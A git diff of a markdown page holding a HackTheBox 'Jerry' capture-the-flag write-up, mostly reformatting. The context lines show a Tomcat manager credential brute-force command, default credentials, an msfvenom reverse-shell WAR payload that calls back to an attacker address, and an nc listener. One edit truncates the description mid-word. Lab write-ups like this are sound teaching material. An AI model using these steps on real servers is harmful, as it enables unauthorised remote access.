@@ -1,19 +1,9 @@
 ---
 description: >-
-  Jerry HackTheBox Easy Windows machine writeup covering Information Leakage, Abusing Tomcat
-  (Intrusion and Privilege Escalation), with practical enumeration, exploitation, foothold, and
-  privilege escalation notes.
+  Jerry HackTheBox Easy Windows machine writeup covering Information Leakage,
+  Abusing Tomcat (Intrusion and Privilege Escalation), with practical
+  enumeration, exploitation, foothold, and privilege escal
 icon: windows
-tags:
-  - ctf-writeup
-  - hackthebox
-  - hackthebox-machine
-  - windows
-  - easy
-  - jerry
-  - information-leakage
-  - penetration-testing
-  - privilege-escalation
 layout:
   width: default
   title:
@@ -32,6 +22,16 @@ layout:
     visible: false
   actions:
     visible: true
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - windows
+  - easy
+  - jerry
+  - information-leakage
+  - penetration-testing
+  - privilege-escalation
 ---
 
 # Jerry HackTheBox Writeup
@@ -103,7 +103,7 @@ We try to access the `/manager/html` panel with default credentials (e.g. `admin
 
 {% embed url="https://github.com/bl4de/security-tools/blob/master/apache-tomcat-login-bruteforce.py" %}
 
-/*/* Brute Force Attack on Identifiers/*/*
+/_/_ Brute Force Attack on Identifiers/_/_
 
 We use the SecLists `tomcat-betterdefaultpasslist.txt` dictionary to perform a raw force attack on the credentials:
 
@@ -113,8 +113,7 @@ To automate this task, we use a Python script:
 python3 apache-tomcat-login-bruteforce.py -H 10.10.10.95 -p 8080 -P http
 ```
 
-**Result:** Valid credentials found are:/
-`tomcat:s3cret`
+**Result:** Valid credentials found are:/ `tomcat:s3cret`
 
 <figure><img src="../../../.gitbook/assets/image (1006).png" alt=""><figcaption></figcaption></figure>
 
@@ -122,8 +121,7 @@ python3 apache-tomcat-login-bruteforce.py -H 10.10.10.95 -p 8080 -P http
 
 ### Vulnerability Tomcat:
 
-**1. Generation of a WAR File:**/
-We use `msfvenom` to create a WAR file containing an inverted shell:
+**1. Generation of a WAR File:**/ We use `msfvenom` to create a WAR file containing an inverted shell:
 
 ```bash
 msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.14.15 LPORT=443 -f war -o reverse.war
@@ -131,13 +129,11 @@ msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.14.15 LPORT=443 -f war -o rev
 
 <figure><img src="../../../.gitbook/assets/image (1008).png" alt=""><figcaption></figcaption></figure>
 
-**2. Deployment via Manager Tomcat:**/
-We upload the WAR file to the `/manager/html` panel.
+**2. Deployment via Manager Tomcat:**/ We upload the WAR file to the `/manager/html` panel.
 
 <figure><img src="../../../.gitbook/assets/image (1009).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**3. Listen to the Inverse Shell:**/
-We set up a lister to capture the inverted connection:
+**3. Listen to the Inverse Shell:**/ We set up a lister to capture the inverted connection:
 
 ```bash
 rlwrap nc -nlvp 443
